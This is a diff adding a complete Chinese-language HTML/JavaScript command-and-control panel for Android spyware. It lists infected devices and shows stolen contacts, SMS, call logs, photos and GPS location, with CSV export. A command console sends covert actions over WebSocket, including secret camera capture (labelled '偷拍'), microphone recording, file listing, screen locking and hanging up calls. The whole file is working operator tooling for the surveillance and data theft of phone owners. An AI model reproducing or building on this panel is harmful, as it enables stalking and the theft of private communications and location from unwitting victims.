@@ -1,0 +1,403 @@
+<!DOCTYPE html>
+<html lang="zh">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>控制台</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  :root{--bg:#f0f2f5;--side:#001529;--primary:#1677ff;--border:#e5e6eb;--txt:#1f2937;--muted:#86909c}
+  body{font-family:-apple-system,"Segoe UI",Roboto,"Microsoft YaHei",sans-serif;background:var(--bg);color:var(--txt);display:flex;min-height:100vh}
+  /* 侧边栏 */
+  .side{width:220px;background:var(--side);color:#fff;flex-shrink:0;display:flex;flex-direction:column}
+  .logo{padding:20px 18px;font-size:18px;font-weight:bold;border-bottom:1px solid rgba(255,255,255,.1)}
+  .logo span{color:#4dabf7}
+  .menu{flex:1;padding:10px 0}
+  .menu a{display:flex;align-items:center;gap:10px;padding:13px 20px;color:#c9d4e3;text-decoration:none;font-size:14px;cursor:pointer;transition:.15s}
+  .menu a:hover{background:rgba(255,255,255,.08);color:#fff}
+  .menu a.active{background:var(--primary);color:#fff}
+  .menu a .ic{font-size:16px}
+  .logout{padding:16px 20px;border-top:1px solid rgba(255,255,255,.1);font-size:13px;color:#8a94a6}
+  .logout a{color:#4dabf7;cursor:pointer;text-decoration:none}
+  /* 主区 */
+  .main{flex:1;display:flex;flex-direction:column;min-width:0}
+  .topbar{background:#fff;padding:0 20px;height:56px;display:flex;align-items:center;justify-content:space-between;border-bottom:1px solid var(--border)}
+  .topbar .dev-sel{display:flex;align-items:center;gap:8px}
+  .topbar select{padding:7px 10px;border:1px solid var(--border);border-radius:6px;font-size:14px;min-width:260px;background:#fff}
+  .topbar .who{font-size:13px;color:var(--muted)}
+  .content{flex:1;padding:20px;overflow:auto}
+  .card{background:#fff;border-radius:10px;padding:20px;margin-bottom:16px;box-shadow:0 1px 3px rgba(0,0,0,.06)}
+  .card h3{font-size:16px;margin-bottom:16px;display:flex;align-items:center;justify-content:space-between}
+  .card h3 .tools{display:flex;gap:8px;align-items:center}
+  .card h3 .tools input{padding:7px 10px;border:1px solid var(--border);border-radius:6px;font-size:13px;width:200px}
+  .card h3 .tools button{padding:7px 14px;border:none;border-radius:6px;background:var(--primary);color:#fff;font-size:13px;cursor:pointer}
+  .card h3 .tools button.gray{background:#f0f2f5;color:#4e5969}
+  table{width:100%;border-collapse:collapse;font-size:13px}
+  th,td{padding:10px 12px;text-align:left;border-bottom:1px solid var(--border)}
+  th{background:#f7f8fa;color:#4e5969;font-weight:600;white-space:nowrap}
+  tr:hover td{background:#fafbfc}
+  /* 统计卡片 */
+  .stats{display:grid;grid-template-columns:repeat(auto-fit,minmax(160px,1fr));gap:14px;margin-bottom:16px}
+  .stat{background:#fff;border-radius:10px;padding:18px;box-shadow:0 1px 3px rgba(0,0,0,.06)}
+  .stat .n{font-size:26px;font-weight:bold;color:var(--primary)}
+  .stat .l{font-size:13px;color:var(--muted);margin-top:4px}
+  /* 状态点 */
+  .dot{display:inline-block;width:8px;height:8px;border-radius:50%;margin-right:6px}
+  .dot.on{background:#00b42a}
+  .dot.off{background:#c9cdd4}
+  .tag{display:inline-block;padding:2px 8px;border-radius:4px;font-size:12px;background:#e8f3ff;color:#1677ff;margin-right:4px}
+  .tag.gray{background:#f2f3f5;color:#86909c}
+  /* 相册网格 */
+  .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));gap:12px}
+  .grid .ph{border:1px solid var(--border);border-radius:8px;overflow:hidden;background:#fafafa}
+  .grid .ph img{width:100%;height:130px;object-fit:cover;display:block}
+  .grid .ph .nm{padding:6px 8px;font-size:12px;color:var(--muted);white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+  .empty{color:var(--muted);text-align:center;padding:40px 0}
+  .loc-box{font-size:14px;line-height:2}
+  .loc-box b{color:var(--primary)}
+  /* 命令 */
+  .cmd-row{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+  .cmd-row input[type=text]{flex:1;min-width:200px;padding:9px 12px;border:1px solid var(--border);border-radius:6px;font-size:14px}
+  .cmd-row input.args{flex:2}
+  .cmd-row button{padding:9px 20px;background:var(--primary);color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:bold;cursor:pointer}
+  pre{background:#0d1117;color:#c9d1d9;border-radius:8px;padding:14px;min-height:260px;white-space:pre-wrap;word-break:break-all;font-size:12.5px;font-family:ui-monospace,Consolas,monospace;overflow:auto;max-height:480px}
+  .quick{display:flex;flex-wrap:wrap;gap:8px;margin-bottom:12px}
+  .quick button{padding:6px 12px;border:1px solid var(--border);border-radius:6px;background:#fff;color:#4e5969;font-size:12px;cursor:pointer}
+  .quick button:hover{border-color:var(--primary);color:var(--primary)}
+</style>
+</head>
+<body>
+<div class="side">
+  <div class="logo">📡 <span>控制台</span></div>
+  <div class="menu">
+    <a data-page="dash" class="active"><span class="ic">📊</span>设备总览</a>
+    <a data-page="contacts"><span class="ic">👥</span>通讯录</a>
+    <a data-page="sms"><span class="ic">💬</span>短信记录</a>
+    <a data-page="calllog"><span class="ic">📞</span>通话记录</a>
+    <a data-page="photos"><span class="ic">🖼️</span>相册</a>
+    <a data-page="loc"><span class="ic">📍</span>定位</a>
+    <a data-page="command"><span class="ic">⌨️</span>命令下发</a>
+  </div>
+  <div class="logout">用户：<span id="uname"></span> <a onclick="logout()">退出</a></div>
+</div>
+
+<div class="main">
+  <div class="topbar">
+    <div class="dev-sel">当前设备：
+      <select id="devSel" onchange="onDevChange()"><option value="">-- 全部设备 --</option></select>
+    </div>
+    <div class="who" id="clock"></div>
+  </div>
+  <div class="content" id="content"></div>
+</div>
+
+<script>
+let token = localStorage.getItem('c2_token') || '';
+// 从 URL query 读 token（登录跳转带过来的）
+const qp = new URLSearchParams(location.search);
+if (qp.get('token')) {
+  token = qp.get('token');
+  localStorage.setItem('c2_token', token);
+}
+let devices = [];
+let selectedDev = '';
+let ws = null;
+
+function hd(){ return { 'Authorization':'Bearer '+token, 'Content-Type':'application/json' }; }
+
+async function api(url, opt){
+  const r = await fetch(url, Object.assign({headers:hd()}, opt||{}));
+  if(r.status===401){ logout(); throw new Error('unauth'); }
+  return r.json();
+}
+
+// ---------- 登录校验 ----------
+(async function(){
+  if(!token){ location.href='/'; return; }
+  try{ await api('/api/devices'); }catch(e){ return; }
+  document.getElementById('uname').textContent = 'admin';
+  connectWs();
+  refreshDevices();
+})();
+
+function connectWs(){
+  const proto = location.protocol==='https:'?'wss:':'ws:';
+  ws = new WebSocket(proto+'//'+location.host+'/panel?token='+encodeURIComponent(token));
+  ws.onmessage = (e)=>{
+    let m; try{ m=JSON.parse(e.data); }catch(_){ return; }
+    if(m.type==='devices'){ devices = m.data; renderDeviceSelect(); if(currentPage==='dash') renderDash(); }
+    else if(m.type==='result'){ logResult(m); }
+  };
+  ws.onclose = ()=>{ setTimeout(connectWs, 3000); };
+}
+
+async function refreshDevices(){
+  try{ devices = await api('/api/devices'); }catch(_){ return; }
+  renderDeviceSelect();
+  if(currentPage==='dash') renderDash();
+}
+setInterval(refreshDevices, 10000);
+
+function renderDeviceSelect(){
+  const sel = document.getElementById('devSel');
+  const prev = selectedDev;
+  sel.innerHTML = '<option value="">-- 全部设备 --</option>';
+  devices.forEach(d=>{
+    const o = document.createElement('option');
+    o.value = d.id;
+    o.textContent = d.id + (d.online?' ●':'') + (d.info&&d.info.model?(' | '+d.info.model):'');
+    sel.appendChild(o);
+  });
+  sel.value = prev || '';
+  selectedDev = sel.value;
+}
+
+// ---------- 菜单切换 ----------
+let currentPage = 'dash';
+document.querySelectorAll('.menu a').forEach(a=>{
+  a.onclick = ()=>{
+    document.querySelectorAll('.menu a').forEach(x=>x.classList.remove('active'));
+    a.classList.add('active');
+    switchPage(a.dataset.page);
+  };
+});
+
+function switchPage(p){
+  currentPage = p;
+  const c = document.getElementById('content');
+  if(p==='dash') renderDash();
+  else if(p==='contacts') renderData('contacts');
+  else if(p==='sms') renderData('sms');
+  else if(p==='calllog') renderData('calllog');
+  else if(p==='photos') renderData('photos');
+  else if(p==='loc') renderLoc();
+  else if(p==='command') renderCommand();
+}
+
+// ---------- 设备总览 ----------
+function renderDash(){
+  const on = devices.filter(d=>d.online).length;
+  const c = document.getElementById('content');
+  c.innerHTML = `
+    <div class="stats">
+      <div class="stat"><div class="n">${devices.length}</div><div class="l">设备总数</div></div>
+      <div class="stat"><div class="n">${on}</div><div class="l">在线设备</div></div>
+      <div class="stat"><div class="n">${devices.length-on}</div><div class="l">离线设备</div></div>
+    </div>
+    <div class="card">
+      <h3>设备列表 <span class="tools"><button class="gray" onclick="refreshDevices()">刷新</button></span></h3>
+      <table>
+        <thead><tr><th>设备 ID</th><th>型号</th><th>系统</th><th>状态</th><th>最后上线</th><th>数据</th><th>操作</th></tr></thead>
+        <tbody>
+          ${devices.length?devices.map(d=>`
+            <tr>
+              <td>${d.id}</td>
+              <td>${d.info&&d.info.brand?d.info.brand+' ':''}${d.info&&d.info.model||'-'}</td>
+              <td>${d.info&&d.info.android||'-'}</td>
+              <td><span class="dot ${d.online?'on':'off'}"></span>${d.online?'在线':'离线'}</td>
+              <td>${d.lastSeen?new Date(d.lastSeen).toLocaleString():'-'}</td>
+              <td>
+                ${d.hasContacts?'<span class="tag">通讯录</span>':''}
+                ${d.hasSms?'<span class="tag">短信</span>':''}
+                ${d.hasCalllog?'<span class="tag">通话</span>':''}
+                ${d.hasPhotos?'<span class="tag">相册</span>':''}
+                ${d.hasLoc?'<span class="tag">定位</span>':''}
+              </td>
+              <td><a style="color:var(--primary);cursor:pointer" onclick="selDev('${d.id}','contacts')">查看通讯录</a></td>
+            </tr>`).join(''):'<tr><td colspan="7" class="empty">暂无设备</td></tr>'}
+        </tbody>
+      </table>
+    </div>`;
+}
+
+function selDev(id, page){
+  selectedDev = id;
+  document.getElementById('devSel').value = id;
+  switchPage(page);
+}
+function onDevChange(){
+  selectedDev = document.getElementById('devSel').value;
+  switchPage(currentPage);
+}
+
+// ---------- 数据页 ----------
+const TYPE_META = {
+  contacts:{title:'通讯录', cols:[['name','姓名'],['num','电话'],['email','邮箱']], key:'num'},
+  sms:{title:'短信记录', cols:[['addr','号码'],['body','内容'],['date','时间'],['type','类型']], key:'addr'},
+  calllog:{title:'通话记录', cols:[['num','号码'],['type','类型'],['date','时间'],['dur','时长(秒)']], key:'num'},
+};
+
+async function renderData(type){
+  const c = document.getElementById('content');
+  const meta = TYPE_META[type];
+  if(type==='photos'){ renderPhotos(); return; }
+  c.innerHTML = `<div class="card"><h3>${meta.title}</h3><div class="empty">请选择设备</div></div>`;
+  if(!selectedDev){ return; }
+  c.innerHTML = `<div class="card"><h3>${meta.title}</h3><div class="empty">加载中...</div></div>`;
+  try{
+    const r = await api('/api/data/'+encodeURIComponent(selectedDev)+'/'+type);
+    const data = (r.data && (r.data.data||r.data)) || [];
+    c.innerHTML = `
+      <div class="card">
+        <h3>${meta.title} <span class="tools">
+          <input id="kw" placeholder="搜索..." oninput="filterTable()">
+          <button onclick="exportCsv('${type}')">导出 CSV</button>
+        </span></h3>
+        <div id="tbl"></div>
+      </div>`;
+    window.__data = data;
+    drawTable(data);
+  }catch(e){ c.innerHTML = `<div class="card"><h3>${meta.title}</h3><div class="empty">加载失败</div></div>`; }
+}
+
+function drawTable(data){
+  const meta = TYPE_META[currentPage];
+  const t = document.getElementById('tbl');
+  if(!data.length){ t.innerHTML = '<div class="empty">暂无数据（先在命令下发页执行一次对应命令采集）</div>'; return; }
+  let html = '<table><thead><tr>'+meta.cols.map(x=>`<th>${x[1]}</th>`).join('')+'</tr></thead><tbody>';
+  data.forEach(row=>{
+    html += '<tr>'+meta.cols.map(x=>{
+      let v = row[x[0]];
+      if(x[0]==='date' && v) v = new Date(Number(v)).toLocaleString();
+      if(x[0]==='type' && currentPage==='sms') v = v==1?'接收':'发送';
+      if(x[0]==='type' && currentPage==='calllog') v = ['','来电','去电','未接'][v]||v;
+      return `<td>${esc(v)}</td>`;
+    }).join('')+'</tr>';
+  });
+  t.innerHTML = html+'</tbody></table>';
+}
+function filterTable(){
+  const kw = (document.getElementById('kw').value||'').toLowerCase();
+  drawTable((window.__data||[]).filter(r=>JSON.stringify(r).toLowerCase().includes(kw)));
+}
+function esc(v){ return String(v==null?'':v).replace(/[<>&]/g,c=>({'<':'&lt;','>':'&gt;','&':'&amp;'}[c])); }
+
+function exportCsv(type){
+  const meta = TYPE_META[type];
+  const data = window.__data||[];
+  if(!data.length){ alert('无数据'); return; }
+  const head = meta.cols.map(x=>x[1]).join(',');
+  const rows = data.map(r=>meta.cols.map(x=>{
+    let v = r[x[0]]==null?'':r[x[0]];
+    if(x[0]==='date') v = new Date(Number(v)).toLocaleString();
+    return '"'+String(v).replace(/"/g,'""')+'"';
+  }).join(','));
+  const blob = new Blob(['\ufeff'+head+'\n'+rows.join('\n')], {type:'text/csv;charset=utf-8'});
+  const a = document.createElement('a');
+  a.href = URL.createObjectURL(blob);
+  a.download = type+'_'+selectedDev+'.csv';
+  a.click();
+}
+
+// ---------- 相册 ----------
+async function renderPhotos(){
+  const c = document.getElementById('content');
+  c.innerHTML = `<div class="card"><h3>相册</h3><div class="empty">请选择设备</div></div>`;
+  if(!selectedDev) return;
+  c.innerHTML = `<div class="card"><h3>相册</h3><div class="empty">加载中...</div></div>`;
+  try{
+    const r = await api('/api/data/'+encodeURIComponent(selectedDev)+'/photos');
+    const data = (r.data && (r.data.data||r.data)) || [];
+    if(!data.length){ c.innerHTML = `<div class="card"><h3>相册</h3><div class="empty">暂无图片（先执行一次 photos 命令采集）</div></div>`; return; }
+    c.innerHTML = `<div class="card"><h3>相册 <span class="tools">共 ${data.length} 张</span></h3>
+      <div class="grid">${data.map(p=>`
+        <div class="ph"><img src="data:image/jpeg;base64,${p.data}" loading="lazy" onclick="window.open('data:image/jpeg;base64,${p.data}')">
+        <div class="nm">${esc(p.name)}</div></div>`).join('')}</div></div>`;
+  }catch(e){ c.innerHTML = `<div class="card"><h3>相册</h3><div class="empty">加载失败</div></div>`; }
+}
+
+// ---------- 定位 ----------
+async function renderLoc(){
+  const c = document.getElementById('content');
+  c.innerHTML = `<div class="card"><h3>定位</h3><div class="empty">请选择设备</div></div>`;
+  if(!selectedDev) return;
+  c.innerHTML = `<div class="card"><h3>定位</h3><div class="empty">加载中...</div></div>`;
+  try{
+    const r = await api('/api/data/'+encodeURIComponent(selectedDev)+'/loc');
+    const loc = (r.data && (r.data.data||r.data)) || null;
+    if(!loc){ c.innerHTML = `<div class="card"><h3>定位</h3><div class="empty">暂无定位（先执行一次 loc 命令）</div></div>`; return; }
+    const lat = loc.lat, lng = loc.lng;
+    c.innerHTML = `
+      <div class="card"><h3>定位</h3>
+        <div class="loc-box">
+          纬度：<b>${lat}</b><br>
+          经度：<b>${lng}</b><br>
+          精度：<b>${loc.acc||'-'} 米</b><br>
+          来源：<b>${esc(loc.provider||'-')}</b><br>
+          <a href="https://www.openstreetmap.org/?mlat=${lat}&mlon=${lng}#map=15/${lat}/${lng}" target="_blank" style="color:var(--primary)">在地图上查看 →</a>
+        </div>
+      </div>`;
+  }catch(e){ c.innerHTML = `<div class="card"><h3>定位</h3><div class="empty">加载失败</div></div>`; }
+}
+
+// ---------- 命令下发 ----------
+function renderCommand(){
+  const c = document.getElementById('content');
+  c.innerHTML = `
+    <div class="card"><h3>命令下发</h3><div class="empty">请选择设备</div></div>`;
+  if(!selectedDev) return;
+  c.innerHTML = `
+    <div class="card"><h3>命令下发</h3>
+      <div class="quick">
+        <button onclick="quickCmd('info')">info 设备信息</button>
+        <button onclick="quickCmd('loc')">loc 定位</button>
+        <button onclick="quickCmd('sms')">sms 短信</button>
+        <button onclick="quickCmd('calllog')">calllog 通话记录</button>
+        <button onclick="quickCmd('contacts')">contacts 通讯录</button>
+        <button onclick="quickCmd('photos')">photos 相册</button>
+        <button onclick="quickCmd('cam_pic')">cam_pic 偷拍</button>
+        <button onclick="quickCmd('mic_start')">mic_start 录音</button>
+        <button onclick="quickCmd('mic_stop')">mic_stop 停录</button>
+        <button onclick="quickCmd('fs_list')">fs_list 文件</button>
+        <button onclick="quickCmd('lock')">lock 锁屏</button>
+        <button onclick="quickCmd('endcall')">endcall 挂断</button>
+      </div>
+      <div class="cmd-row">
+        <input type="text" id="cmd" placeholder="命令，如 info / sms / cam_pic">
+        <input type="text" id="args" class="args" placeholder='参数 JSON，如 {"num":"10086"} 或 {"path":"/sdcard"}'>
+        <button onclick="sendCmd()">下发</button>
+      </div>
+      <pre id="log">命令结果实时显示在这里...</pre>
+    </div>`;
+}
+function quickCmd(cmd){
+  document.getElementById('cmd').value = cmd;
+  document.getElementById('args').value = '';
+  sendCmd();
+}
+function sendCmd(){
+  const cmd = document.getElementById('cmd').value.trim();
+  if(!cmd){ return; }
+  let args = {};
+  const a = document.getElementById('args').value.trim();
+  if(a){ try{ args = JSON.parse(a); }catch(e){ logLine('[!] 参数 JSON 格式错误'); return; } }
+  if(!ws || ws.readyState!==1){ logLine('[!] 面板未连接'); return; }
+  ws.send(JSON.stringify({type:'cmd', id:String(Date.now()), deviceId:selectedDev, cmd, args}));
+  logLine('[→] 下发: '+cmd+' '+a);
+}
+function logResult(m){
+  if(m.deviceId!==selectedDev) return;
+  const res = m.result;
+  // 偷拍照片：不打印 base64 乱码，提示已存相册 + 自动刷新
+  if(m.cmd === 'cam_pic'){
+    if(res && res.ok){
+      logLine(`[${m.deviceId}] ${m.cmd} => 已拍照，存入相册 (${res.name||''} ${res.size||0}字节)`);
+      if(currentPage === 'photos') renderPhotos();
+      else if(currentPage === 'dash') renderDash();
+    } else {
+      logLine(`[${m.deviceId}] ${m.cmd} => 拍照失败: ${res&&res.error||'unknown'}`);
+    }
+    return;
+  }
+  logLine(`[${m.deviceId}] ${m.cmd} => ${JSON.stringify(res)}`);
+}
+function logLine(s){
+  const l = document.getElementById('log');
+  if(l){ l.textContent += '\n'+s; l.scrollTop = l.scrollHeight; }
+}
+
+function logout(){ localStorage.removeItem('c2_token'); location.href='/'; }
+setInterval(()=>{ const c=document.getElementById('clock'); if(c) c.textContent = new Date().toLocaleString(); }, 1000);
+</script>
+</body>
+</html>
